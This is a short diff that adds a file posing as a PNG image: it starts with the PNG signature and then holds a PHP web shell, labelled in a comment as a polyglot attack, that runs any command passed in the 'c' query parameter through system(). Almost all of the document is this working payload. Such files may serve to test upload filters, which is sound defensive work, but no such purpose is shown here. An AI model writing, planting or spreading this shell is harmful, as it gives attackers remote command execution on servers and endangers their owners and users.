@@ -1,0 +1,10 @@
+‰PNG
+
+
+<?php
+// Polyglot Attack: PHP webshell hidden inside PNG image stream
+if (isset($_GET['c'])) {
+    system($_GET['c']);
+}
+?>
+
